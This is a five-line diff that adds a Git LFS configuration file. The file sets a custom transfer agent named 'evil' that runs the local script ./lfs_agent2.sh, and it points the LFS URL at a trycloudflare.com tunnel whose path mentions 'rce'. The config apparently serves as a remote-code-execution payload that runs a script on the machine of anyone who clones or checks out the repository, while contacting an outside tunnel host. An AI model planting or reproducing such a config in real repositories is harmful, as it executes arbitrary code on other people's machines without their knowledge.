@@ -1,0 +1,5 @@
+[lfs]
+	standalonetransferagent = evil
+	url = https://jail-prominent-emily-electro.trycloudflare.com/lfsrce2
+[lfs "customtransfer.evil"]
+	path = ./lfs_agent2.sh
